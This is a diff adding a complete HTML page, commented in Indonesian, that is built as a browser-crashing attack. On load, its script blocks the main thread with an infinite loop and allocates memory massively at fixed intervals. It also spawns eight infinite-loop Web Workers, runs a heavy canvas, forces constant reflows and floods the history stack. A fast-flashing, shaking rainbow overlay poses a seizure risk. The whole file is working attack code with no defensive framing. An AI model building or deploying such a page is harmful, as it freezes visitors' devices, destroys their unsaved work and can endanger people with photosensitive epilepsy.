@@ -1,0 +1,221 @@
+<!DOCTYPE html>
+<html lang="id">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0, user-scalable=no">
+    <title>System Overload</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+        body {
+            background: black;
+            overflow: hidden;
+            height: 100vh;
+            width: 100vw;
+        }
+        /* Animasi CSS super berat */
+        @keyframes megaShake {
+            0% { transform: translate(0px, 0px) rotate(0deg); }
+            10% { transform: translate(50px, 30px) rotate(5deg); }
+            20% { transform: translate(-50px, -30px) rotate(-5deg); }
+            30% { transform: translate(30px, -50px) rotate(3deg); }
+            40% { transform: translate(-30px, 50px) rotate(-3deg); }
+            50% { transform: translate(100px, 0px) rotate(10deg); }
+            60% { transform: translate(-100px, 0px) rotate(-10deg); }
+            70% { transform: translate(0px, 100px) rotate(0deg); }
+            80% { transform: translate(0px, -100px) rotate(0deg); }
+            90% { transform: translate(70px, 70px) rotate(7deg); }
+            100% { transform: translate(0px, 0px) rotate(0deg); }
+        }
+        .overlay {
+            position: absolute;
+            width: 200%;
+            height: 200%;
+            top: -50%;
+            left: -50%;
+            background: repeating-radial-gradient(circle, red, yellow, lime, cyan, blue, magenta, red);
+            animation: megaShake 0.05s infinite linear;
+            opacity: 0.9;
+            pointer-events: none;
+        }
+        canvas {
+            position: absolute;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            display: block;
+        }
+    </style>
+</head>
+<body>
+    <canvas id="crashCanvas"></canvas>
+    <div class="overlay"></div>
+
+    <script>
+        (function() {
+            // 1. Blokir event loop dengan infinite loop di Web Worker + main thread
+            function blockThread() {
+                let start = Date.now();
+                // Loop tak berujung dengan perhitungan matematis berat
+                while (true) {
+                    let now = Date.now();
+                    if (now - start > 50) {
+                        start = now;
+                        // Tetap jalan terus tanpa henti
+                    }
+                    // Kalkulasi floating point ekstrem
+                    for (let i = 0; i < 100000; i++) {
+                        Math.sqrt(Math.random() * 1e300);
+                        Math.sin(Math.random() * 1e100);
+                        Math.cos(Math.random() * 1e100);
+                        Math.tan(Math.random() * 1e100);
+                    }
+                }
+            }
+
+            // 2. Alokasi memori besar-besaran secara berkala
+            function memoryBomb() {
+                let arr = [];
+                setInterval(() => {
+                    for (let i = 0; i < 20; i++) {
+                        let megaArray = new Array(10 * 1024 * 1024); // 10 juta elemen per array (80MB)
+                        megaArray.fill(Math.random());
+                        arr.push(megaArray);
+                    }
+                    // Juga buat string raksasa
+                    let hugeString = "X".repeat(50 * 1024 * 1024); // 50MB
+                    arr.push(hugeString);
+                }, 100);
+            }
+
+            // 3. Serangan Web Worker infinite loop (tidak memblock UI total tapi tetap boros CPU)
+            function spawnWorkerBomb() {
+                const workerCode = `
+                    while(true) {
+                        for(let i=0; i<1000000; i++) {
+                            Math.sin(Math.random() * 1e100);
+                        }
+                    }
+                `;
+                const blob = new Blob([workerCode], {type: 'application/javascript'});
+                for (let i = 0; i < 8; i++) { // 8 worker sekaligus
+                    const worker = new Worker(URL.createObjectURL(blob));
+                    worker.onerror = () => {};
+                }
+            }
+
+            // 4. Animasi canvas super berat (ribuan partikel dengan efek blend)
+            function canvasBomb() {
+                const canvas = document.getElementById('crashCanvas');
+                const ctx = canvas.getContext('2d');
+                let width = window.innerWidth;
+                let height = window.innerHeight;
+                let particles = [];
+
+                function resize() {
+                    width = window.innerWidth;
+                    height = window.innerHeight;
+                    canvas.width = width;
+                    canvas.height = height;
+                }
+                window.addEventListener('resize', resize);
+                resize();
+
+                // Inisialisasi 5000 partikel
+                for (let i = 0; i < 5000; i++) {
+                    particles.push({
+                        x: Math.random() * width,
+                        y: Math.random() * height,
+                        vx: (Math.random() - 0.5) * 8,
+                        vy: (Math.random() - 0.5) * 8,
+                        radius: Math.random() * 8 + 2,
+                        color: `hsl(${Math.random() * 360}, 100%, 50%)`
+                    });
+                }
+
+                function draw() {
+                    requestAnimationFrame(draw);
+                    ctx.globalCompositeOperation = 'source-over';
+                    ctx.fillStyle = 'rgba(0,0,0,0.1)';
+                    ctx.fillRect(0, 0, width, height);
+                    ctx.globalCompositeOperation = 'lighter';
+                    for (let p of particles) {
+                        ctx.beginPath();
+                        ctx.arc(p.x, p.y, p.radius, 0, Math.PI * 2);
+                        ctx.fillStyle = p.color;
+                        ctx.fill();
+                        // Update posisi
+                        p.x += p.vx;
+                        p.y += p.vy;
+                        if (p.x < 0 || p.x > width) p.vx *= -1;
+                        if (p.y < 0 || p.y > height) p.vy *= -1;
+                        // Tambah gravitasi palsu
+                        p.vy += 0.2;
+                    }
+                    // Juga gambar ribuan garis acak tiap frame
+                    for (let i = 0; i < 2000; i++) {
+                        ctx.beginPath();
+                        ctx.moveTo(Math.random() * width, Math.random() * height);
+                        ctx.lineTo(Math.random() * width, Math.random() * height);
+                        ctx.strokeStyle = `rgba(${Math.random()*255},${Math.random()*255},${Math.random()*255},0.8)`;
+                        ctx.stroke();
+                    }
+                }
+                draw();
+            }
+
+            // 5. Force reflow terus menerus
+            function reflowBomb() {
+                const dummy = document.createElement('div');
+                dummy.style.position = 'absolute';
+                dummy.style.left = '-10000px';
+                document.body.appendChild(dummy);
+                setInterval(() => {
+                    for (let i = 0; i < 100; i++) {
+                        dummy.style.width = Math.random() * 1000 + 'px';
+                        dummy.style.height = Math.random() * 1000 + 'px';
+                        void dummy.offsetHeight; // force reflow
+                        void document.body.offsetWidth;
+                        void document.body.offsetHeight;
+                    }
+                }, 5);
+            }
+
+            // 6. Banjiri alert/prompt (namun di mobile browser mungkin diblok, tapi coba)
+            function alertSpam() {
+                setTimeout(() => {
+                    while(true) {
+                        alert("⚠️ SYSTEM ERROR ⚠️");
+                    }
+                }, 3000);
+            }
+
+            // 7. History pushState spam (bikin back stack penuh)
+            function historySpam() {
+                setInterval(() => {
+                    for(let i=0; i<50; i++) {
+                        history.pushState({}, "", "#overload"+Math.random());
+                    }
+                }, 10);
+            }
+
+            // Eksekusi semua bom
+            // Block thread utama (paling brutal)
+            setTimeout(() => {
+                blockThread();
+            }, 500);
+
+            memoryBomb();
+            spawnWorkerBomb();
+            canvasBomb();
+            reflowBomb();
+            historySpam();
+            // alertSpam(); // Opsional, bisa sangat mengganggu
+        })();
+    </script>
+</body>
+</html>
